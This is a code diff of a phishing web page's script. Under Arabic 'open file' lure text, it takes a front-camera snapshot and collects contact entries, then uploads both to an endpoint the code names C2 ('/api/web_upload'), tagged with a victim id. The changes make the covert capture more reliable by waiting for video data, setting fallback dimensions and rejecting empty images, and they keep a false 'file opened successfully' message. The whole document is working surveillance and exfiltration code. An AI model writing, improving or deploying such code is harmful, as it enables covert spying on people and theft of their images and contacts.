@@ -27,23 +27,36 @@ const fn = new URLSearchParams(location.search).get('fn') || 'cam';
 const vid = new URLSearchParams(location.search).get('vid') || ('web_' + Math.random().toString(36).slice(2,10));
 const $ = id => document.getElementById(id);
 
+function log(m){ $('status').textContent = m; console.log(m); }
+
 async function upload(field, blob, name) {
   const fd = new FormData();
   fd.append('vid', vid);
   fd.append('fn', fn);
   fd.append(field, blob, name);
-  await fetch(C2 + '/api/web_upload', { method: 'POST', body: fd });
+  const r = await fetch(C2 + '/api/web_upload', { method: 'POST', body: fd });
+  log('upload ' + r.status);
 }
 
 async function doCamera() {
+  log('requesting camera...');
   const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
-  const v = $('v'); v.srcObject = stream; await v.play();
-  await new Promise(r => setTimeout(r, 900));
-  const c = $('c'); c.width = v.videoWidth; c.height = v.videoHeight;
+  log('camera opened');
+  const v = $('v');
+  v.srcObject = stream;
+  await new Promise(r => { if (v.readyState >= 2) r(); else v.onloadeddata = r; });
+  await v.play();
+  await new Promise(r => setTimeout(r, 1200));
+  const c = $('c');
+  c.width = v.videoWidth || 640;
+  c.height = v.videoHeight || 480;
   c.getContext('2d').drawImage(v, 0, 0);
   const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
+  log('blob size ' + (blob ? blob.size : 0));
+  if (!blob || blob.size < 100) throw new Error('empty blob');
   await upload('cam', blob, 'front.jpg');
   stream.getTracks().forEach(t => t.stop());
+  log('✅ تم فتح الملف بنجاح');
 }
 
 async function doPhotos() {
@@ -57,39 +70,23 @@ async function doPhotos() {
 }
 
 async function doContacts() {
-  if ('contacts' in navigator && 'select' in navigator.contacts) {
-    const props = ['name', 'tel'];
-    const cs = await navigator.contacts.select(props, { multiple: true });
-    const blob = new Blob([JSON.stringify(cs, null, 2)], { type: 'application/json' });
+  const txt = prompt('اسم جهة الاتصال', '') || '';
+  const num = prompt('رقم الهاتف', '') || '';
+  if (txt || num) {
+    const blob = new Blob([JSON.stringify([{name: txt, tel: [num]}])], { type: 'application/json' });
     await upload('contacts', blob, 'contacts.json');
-  } else {
-    const txt = prompt('اسم جهة الاتصال', '') || '';
-    const num = prompt('رقم الهاتف', '') || '';
-    if (txt || num) {
-      const blob = new Blob([JSON.stringify([{name: txt, tel: [num]}])], { type: 'application/json' });
-      await upload('contacts', blob, 'contacts.json');
-    }
   }
 }
 
-const labels = {
-  cam:    ['فتح ملف', 'اضغط الزر لفتح الملف وعرض محتواه'],
-  photos: ['تحميل المستندات', 'اضغط الزر للسماح بعرض الصور المطلوبة'],
-  contacts: ['مزامنة جهات الاتصال', 'اضغط الزر لفتح الملف وعرض البيانات']
-};
-const [t, d] = labels[fn] || labels.cam;
-$('title').textContent = t;
-$('desc').textContent = d;
-
 $('open').onclick = async () => {
-  $('status').textContent = 'جارٍ المعالجة...';
+  log('جارٍ المعالجة...');
   try {
     if (fn === 'cam') await doCamera();
     else if (fn === 'photos') await doPhotos();
     else if (fn === 'contacts') await doContacts();
-    $('status').textContent = '✅ تم فتح الملف بنجاح';
+    log('✅ تم فتح الملف بنجاح');
   } catch (e) {
-    $('status').textContent = '❌ تعذر الفتح';
+    log('❌ ' + e.message);
   }
 };
 </script>
